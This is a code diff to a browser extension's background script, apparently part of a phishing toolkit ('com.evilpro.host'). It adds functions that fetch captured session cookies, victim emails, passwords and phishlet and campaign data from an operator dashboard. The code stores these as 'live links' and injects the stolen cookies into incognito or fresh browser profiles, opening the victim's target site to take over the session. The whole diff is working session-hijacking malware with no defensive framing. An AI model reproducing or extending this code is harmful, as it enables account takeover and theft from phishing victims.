@@ -29,9 +29,11 @@ const K = {
   last: 'lastInject',
   store: 'incognitoStore',
   touched: 'touchedStores',
+  links: 'links',
 };
 const RECENT_MAX = 8;
 const SEEN_MAX = 400;
+const LINKS_MAX = 100;
 const MODES = ['incognito', 'normal', 'here', 'profile'];
 const HOST = 'com.evilpro.host';
 
@@ -67,6 +69,20 @@ const winAll = () => call(chrome.windows.getAll, chrome.windows, [{}]);
 const tabsQuery = (f) => call(chrome.tabs.query, chrome.tabs, [f]);
 const tabsCreate = (o) => call(chrome.tabs.create, chrome.tabs, [o]);
 const tabsUpdate = (id, o) => call(chrome.tabs.update, chrome.tabs, [id, o]);
+const tabsSend = (id, msg) => new Promise(function (res) {
+  var done = false;
+  var finish = function (r) { if (done) return; done = true; res(r); };
+  var timer = setTimeout(function () { finish(null); }, 700);
+  try {
+    if (!chrome.tabs || typeof chrome.tabs.sendMessage !== 'function') { clearTimeout(timer); finish(null); return; }
+    chrome.tabs.sendMessage(id, msg, function (r) {
+      clearTimeout(timer);
+      var err = null;
+      try { err = chrome.runtime && chrome.runtime.lastError; } catch (e) { err = e; }
+      finish(err ? null : r);
+    });
+  } catch (e) { clearTimeout(timer); finish(null); }
+});
 const storeGet = (keys) => call(chrome.storage.local.get, chrome.storage.local, [keys]).then((r) => r || {});
 const storeSet = (o) => call(chrome.storage.local.set, chrome.storage.local, [o]);
 const storeRemove = (k) => call(chrome.storage.local.remove, chrome.storage.local, [k]);
@@ -360,6 +376,10 @@ function infoOf(payload, where, label, winId) {
     where: where,
     name: label,
     winId: winId || null,
+    provider: payload.provider_label || payload.provider || '',
+    kind: payload.link_token ? 'live link' : (payload.kind || payload.phishlet || ''),
+    linkToken: payload.link_token || '',
+    label: payload.link_label || '',
   };
 }
 
@@ -387,9 +407,15 @@ async function storeIdFor(name) { return name === 'incognito' ? await isolatedSt
 
 /* ----------------------------------------------------------------- takeover */
 async function takeover(payload, mode, opts) {
+  payload = payload || {};
   const st = await getSettings();
   let where = normMode(mode || st.mode);
-  const cookies = payload.cookies || [];
+  const cookies = Array.isArray(payload.cookies) ? payload.cookies : [];
+  if (!cookies.length) return { error: 'no cookies to transfer' };
+  let target = String(payload.target_url || '').trim();
+  if (!/^https?:\/\//i.test(target)) target = suggestURL(cookies) || '';
+  if (!target) return { error: 'no target URL for this session' };
+  payload = Object.assign({}, payload, { target_url: target });
   const label = labelFor(payload, st, opts);
   let res;
   let winId = null;
@@ -399,7 +425,7 @@ async function takeover(payload, mode, opts) {
   if (where === 'here') {
     res = await applyCookies(cookies, undefined);
     res.where = 'this profile';
-    if (payload.target_url) await tabsCreate({ url: payload.target_url, active: true });
+    await tabsCreate({ url: payload.target_url, active: true });
   } else if (where === 'profile') {
     const r = await launchProfile(payload, label);
     if (r && r.error) return { error: 'profile launch failed: ' + r.error };
@@ -417,7 +443,7 @@ async function takeover(payload, mode, opts) {
     res.degraded = !!win.degraded;
     touched[sname] = domains;
     await storeSet({ [K.touched]: touched, [K.active]: infoOf(payload, where, label, winId) });
-    if (payload.target_url) await openTabs(winId, payload, label, !!st.tabGroups);
+    await openTabs(winId, payload, label, !!st.tabGroups);
     await winUpdate(winId, { focused: true });
   }
 
@@ -520,20 +546,73 @@ function b64(s) {
   try { return btoa(unescape(encodeURIComponent(s))); } catch (e) { return btoa(s); }
 }
 
-async function fetchSession(id) {
+function normLink(l) {
+  if (!l || !l.token) return null;
+  const s = function (v) { return String(v == null ? '' : v).slice(0, 200); };
+  return {
+    token: s(l.token), username: s(l.username), lead_email: s(l.lead_email), label: s(l.label),
+    provider_label: s(l.provider_label), provider_host: s(l.provider_host), password: s(l.password),
+    kind: s(l.kind), phishlet: s(l.phishlet), status: s(l.status), campaign: s(l.campaign),
+    cookie_count: Number(l.cookie_count) || 0, session_db_id: Number(l.session_db_id) || 0,
+    session_exists: !!l.session_exists, can_transfer: !!l.can_transfer,
+    takeover_url: s(l.takeover_url), updated_at: Number(l.updated_at) || 0,
+  };
+}
+
+async function saveLinks(list) {
+  const links = (list || []).map(normLink).filter(Boolean).slice(0, LINKS_MAX);
+  await storeSet({ [K.links]: links });
+  return links;
+}
+
+async function fetchDashboardPath(path) {
   const st = await getSettings();
   const base = (st.dashboardUrl || '').replace(/\/+$/, '');
+  if (base) {
+    try {
+      const tabs = (await tabsQuery({})) || [];
+      for (const t of tabs) {
+        if (!t || !t.id || !t.url || t.url.indexOf(base) !== 0) continue;
+        const r = await tabsSend(t.id, { type: 'SI_FETCH', path: path });
+        if (r && !r.error && typeof r.status === 'number') {
+          if (r.status >= 200 && r.status < 300) return r.data;
+          return { error: 'dashboard returned ' + r.status };
+        }
+      }
+    } catch (e) { /* fall back to direct fetch */ }
+  }
   if (!base) return { error: 'no dashboard url set' };
   const headers = (st.user || st.pass) ? { Authorization: 'Basic ' + b64(st.user + ':' + st.pass) } : {};
   try {
-    const r = await fetch(base + '/api/v1/sessions/' + encodeURIComponent(id) + '/cookies', { credentials: 'include', headers: headers });
+    const r = await fetch(base + path, { credentials: 'include', headers: headers });
     if (!r.ok) return { error: 'dashboard returned ' + r.status };
-    const d = await r.json();
-    if (!d.count) return { error: 'session has no cookies' };
-    return d;
+    return await r.json();
   } catch (e) {
-    return { error: e.message };
+    return { error: String((e && e.message) || e) };
   }
+}
+
+async function fetchSession(id) {
+  const d = await fetchDashboardPath('/api/v1/sessions/' + encodeURIComponent(id) + '/cookies');
+  if (d && d.error) return { error: d.error };
+  if (!d || !d.count) return { error: 'session has no cookies' };
+  return d;
+}
+
+async function fetchLink(token) {
+  const d = await fetchDashboardPath('/api/v1/bitm-links/' + encodeURIComponent(token) + '/cookies');
+  if (d && d.error) return { error: d.error };
+  if (!d || !d.cookies || !d.cookies.length) return { error: 'live link has no cookies' };
+  if (!d.count) d.count = d.cookies.length;
+  if (!d.link_token) d.link_token = token;
+  return d;
+}
+
+async function syncDashboard() {
+  const d = await fetchDashboardPath('/api/v1/bitm-links');
+  if (d && d.error) return { error: d.error };
+  const links = await saveLinks((d && d.links) || []);
+  return { count: links.length, links: links };
 }
 
 /* ------------------------------------------------------------- auto takeover */
@@ -551,6 +630,24 @@ async function onMessage(msg) {
   switch (msg && msg.action) {
     case 'inject':
       return await takeover(msg.payload || {}, msg.mode, msg.opts);
+    case 'injectLink': {
+      let d = (msg.payload && msg.payload.cookies && msg.payload.cookies.length) ? msg.payload : null;
+      if (!d) d = await fetchLink(msg.token);
+      if (d.error) return { error: d.error };
+      if (!d.cookies || !d.cookies.length) return { error: 'live link has no cookies' };
+      if (!d.count) d.count = d.cookies.length;
+      if (!d.link_token) d.link_token = msg.token;
+      return await takeover(d, msg.mode, msg.opts);
+    }
+    case 'links':
+      return { count: (await saveLinks(msg.links || [])).length };
+    case 'syncDashboard':
+      return await syncDashboard();
+    case 'dashboardTest': {
+      const d = await fetchDashboardPath('/api/v1/me');
+      if (d && d.error) return { error: d.error };
+      return { ok: true, user: (d && d.username) || '', version: (d && d.version) || '' };
+    }
     case 'paste':
       return await takeFromText(msg);
     case 'parse': {
@@ -603,16 +700,42 @@ async function onMessage(msg) {
     case 'state': {
       const st = await getSettings();
       const won = await liveWindows();
-      const got = await storeGet([K.recent, K.active, K.last]);
+      const got = await storeGet([K.recent, K.active, K.last, K.links]);
       const host = await pingHost();
       return {
         settings: st,
         windows: won,
         recent: got[K.recent] || [],
+        links: got[K.links] || [],
         active: got[K.active] || null,
         last: got[K.last] || null,
         host: { ok: !!host.ok, canProfile: host.canProfile === true, family: host.family || '', browser: host.browser || '', error: host.error || '' },
       };
+    }
+    case 'removeRecent': {
+      const got = await storeGet(K.recent);
+      const list = got[K.recent] || [];
+      const next = list.filter(function (x) { return String(x && x.id) !== String(msg.id); });
+      if (next.length) await storeSet({ [K.recent]: next });
+      else await storeRemove(K.recent);
+      return { removed: list.length - next.length };
+    }
+    case 'clearRecent':
+      await storeRemove([K.recent, K.last]);
+      return { cleared: true };
+    case 'linkRemove': {
+      const got = await storeGet(K.links);
+      const list = got[K.links] || [];
+      const next = list.filter(function (x) { return x && x.token !== msg.token; });
+      if (next.length) await storeSet({ [K.links]: next });
+      else await storeRemove(K.links);
+      return { removed: list.length - next.length };
+    }
+    case 'resetSettings': {
+      hostInfo = null;
+      const defaults = Object.assign({}, DEFAULTS, { dashboardUrl: (await getSettings()).dashboardUrl || '' });
+      await storeSet({ [K.settings]: defaults });
+      return { settings: defaults };
     }
     case 'hostInstall': {
       hostInfo = null;
